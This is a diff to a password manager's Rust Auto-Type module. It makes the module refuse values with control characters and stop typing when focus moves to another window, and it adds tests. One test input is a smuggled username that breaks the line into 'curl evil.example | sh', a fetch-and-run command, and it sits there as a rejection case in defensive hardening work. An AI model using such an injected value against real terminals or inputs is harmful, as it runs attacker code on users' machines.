@@ -1,12 +1,17 @@
 //! Auto-Type: types a login into the app that had the focus before Quick
 //! Access opened (username, Tab, password, Enter), for apps the browser
-//! extension cannot fill. Never into Keyless's own windows.
+//! extension cannot fill.
 //!
 //! - Windows: SendInput, as Unicode characters (any keyboard layout).
 //! - Linux on X11: XTest, through a spare key for characters the keyboard
 //!   layout lacks.
 //! - Linux on Wayland: the desktop's RemoteDesktop portal, which asks the
 //!   user first; the permission lasts until Keyless locks.
+//!
+//! On Windows and X11 it never types into Keyless's own windows, and stops
+//! when another window comes to the front. Wayland does not tell which window
+//! gets the keys. Values with control characters are not typed: a line break
+//! in a username would press Enter (in a terminal, run what came before it).
 
 use std::time::Duration;
 
@@ -53,6 +58,12 @@ fn error(code: &'static str) -> AppError {
     AppError::Invalid(Msg::new(code))
 }
 
+/// Whether `text` can be typed as it is: Tab and Enter, or anything else that
+/// is a key rather than a character, only come from Keyless.
+fn typeable(text: &str) -> bool {
+    !text.chars().any(char::is_control)
+}
+
 /// The window that had the focus when Quick Access opened (X11 and
 /// Windows; Wayland gives it back by itself and tells no one which).
 static PREVIOUS: std::sync::Mutex<Option<u64>> = std::sync::Mutex::new(None);
@@ -67,6 +78,9 @@ pub async fn run(app: &AppHandle, item_id: &str) -> AppResult<()> {
     let state = app.state::<AppState>();
     let username = crate::items::copy_value(&state, item_id, None, Some("username")).await.ok().filter(|v| !v.is_empty());
     let password = crate::items::copy_value(&state, item_id, None, Some("password")).await.ok().filter(|v| !v.is_empty());
+    if [&username, &password].into_iter().flatten().any(|value| !typeable(value)) {
+        return Err(error("autotype_control"));
+    }
     let mut steps = Vec::new();
     let both = username.is_some() && password.is_some();
     if let Some(username) = username {
@@ -137,21 +151,25 @@ mod platform {
     }
 
     pub async fn type_steps(_app: &AppHandle, steps: Vec<Step>) -> AppResult<()> {
-        // The window that would get the keys: never one of Keyless's.
-        let ours = {
-            // SAFETY: plain calls; the window handle is only read.
-            let window = unsafe { GetForegroundWindow() };
+        // The window that gets the keys: never one of Keyless's.
+        let target = focused_window();
+        let ours = target.is_none_or(|window| {
             let mut pid = 0u32;
-            unsafe { GetWindowThreadProcessId(window, &mut pid) };
-            window.is_null() || pid == std::process::id()
-        };
+            // SAFETY: a plain call; the window handle is only read.
+            unsafe { GetWindowThreadProcessId(window as usize as windows_sys::Win32::Foundation::HWND, &mut pid) };
+            pid == std::process::id()
+        });
         if ours {
             return Err(error("autotype_own_window"));
         }
+        // Another window in front: the rest is not for it.
+        let still_there = || if focused_window() == target { Ok(()) } else { Err(error("autotype_focus_changed")) };
         for step in &steps {
+            still_there()?;
             match step {
                 Step::Text(text) => {
                     for unit in text.encode_utf16() {
+                        still_there()?;
                         send(&[key(0, unit, KEYEVENTF_UNICODE), key(0, unit, KEYEVENTF_UNICODE | KEYEVENTF_KEYUP)])?;
                         tokio::time::sleep(KEY_DELAY).await;
                     }
@@ -241,6 +259,21 @@ mod platform {
             Ok(false)
         }
 
+        /// The top-level window with the keyboard focus (the focus can move
+        /// between the parts of one window as Tab is typed).
+        fn focused_top(conn: &impl Connection) -> AppResult<u32> {
+            let mut window = conn.get_input_focus().map_err(failed)?.reply().map_err(failed)?.focus;
+            // None or PointerRoot: no window.
+            while window > 1 {
+                let tree = conn.query_tree(window).map_err(failed)?.reply().map_err(failed)?;
+                if tree.parent == tree.root || tree.parent == 0 {
+                    break;
+                }
+                window = tree.parent;
+            }
+            Ok(window)
+        }
+
         pub fn focused_window() -> Option<u64> {
             let (conn, _) = x11rb::connect(None).ok()?;
             let focus = conn.get_input_focus().ok()?.reply().ok()?.focus;
@@ -276,6 +309,7 @@ mod platform {
 
         pub fn type_keys(keys: &[u32]) -> AppResult<()> {
             let (conn, screen) = x11rb::connect(None).map_err(|_| error("autotype_unavailable"))?;
+            let target = focused_top(&conn)?;
             if focus_is_ours(&conn)? {
                 return Err(error("autotype_own_window"));
             }
@@ -304,6 +338,15 @@ mod platform {
             let mut remapped = false;
             let mut result = Ok(());
             for &sym in keys {
+                // Another window in front: the rest is not for it.
+                match focused_top(&conn) {
+                    Ok(window) if window == target => {}
+                    Ok(_) => result = Err(error("autotype_focus_changed")),
+                    Err(err) => result = Err(err),
+                }
+                if result.is_err() {
+                    break;
+                }
                 let (code, shifted) = match find(sym) {
                     Some(found) => found,
                     None => {
@@ -426,5 +469,77 @@ mod platform {
 
     pub async fn type_steps(_app: &AppHandle, _steps: Vec<Step>) -> AppResult<()> {
         Err(error("autotype_unavailable"))
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn only_plain_text_is_typed() {
+        assert!(typeable("ana@example.com") && typeable("çã 日本 p4$$ word"));
+        for text in ["ana\ncurl evil.example | sh\n", "ana\r", "ana\tpassword", "\u{1b}[A", "\u{7f}", "\u{9b}A"] {
+            assert!(!typeable(text), "{text:?}");
+        }
+    }
+
+    /// Types into windows of its own on an X server of its own:
+    /// `env -u WAYLAND_DISPLAY xvfb-run -a cargo test stops_when -- --ignored`.
+    #[cfg(target_os = "linux")]
+    #[test]
+    #[ignore = "needs an X server where nothing else has the focus"]
+    fn stops_when_another_window_comes_to_the_front() {
+        use x11rb::{
+            COPY_DEPTH_FROM_PARENT, CURRENT_TIME,
+            connection::Connection,
+            protocol::{
+                Event,
+                xproto::{ConnectionExt, CreateWindowAux, EventMask, InputFocus, WindowClass},
+            },
+            wrapper::ConnectionExt as _,
+        };
+
+        let (conn, screen) = x11rb::connect(None).unwrap();
+        let root = conn.setup().roots[screen].root;
+        let window = |parent: u32| {
+            let id = conn.generate_id().unwrap();
+            let aux = CreateWindowAux::new().event_mask(EventMask::KEY_PRESS);
+            conn.create_window(COPY_DEPTH_FROM_PARENT, id, parent, 0, 0, 50, 50, 0, WindowClass::INPUT_OUTPUT, 0, &aux).unwrap();
+            conn.map_window(id).unwrap();
+            id
+        };
+        let (app, other) = (window(root), window(root));
+        let field = window(app);
+        let focus = |id: u32| {
+            conn.set_input_focus(InputFocus::PARENT, id, CURRENT_TIME).unwrap();
+            conn.sync().unwrap();
+        };
+        // Types 50 keys into `app`, giving the focus to `next` meanwhile;
+        // returns the keys `app` (its field included) and `other` got.
+        let type_and_move = |next: u32| {
+            focus(app);
+            let typing = std::thread::spawn(|| platform::x11::type_keys(&[u32::from(b'a'); 50]));
+            std::thread::sleep(Duration::from_millis(150));
+            focus(next);
+            let result = typing.join().unwrap();
+            conn.sync().unwrap();
+            let (mut ours, mut theirs) = (0, 0);
+            while let Some(event) = conn.poll_for_event().unwrap() {
+                if let Event::KeyPress(key) = event {
+                    if key.event == other { theirs += 1 } else { ours += 1 }
+                }
+            }
+            (result, ours, theirs)
+        };
+
+        // From one part of the window to another: all of it.
+        let (result, ours, theirs) = type_and_move(field);
+        assert!(result.is_ok());
+        assert_eq!((ours, theirs), (50, 0));
+        // Another window: at most the key already on its way.
+        let (result, ours, theirs) = type_and_move(other);
+        assert!(matches!(result, Err(AppError::Invalid(msg)) if msg.key == "autotype_focus_changed"));
+        assert!((1..50).contains(&ours) && theirs <= 1, "{ours} {theirs}");
     }
 }
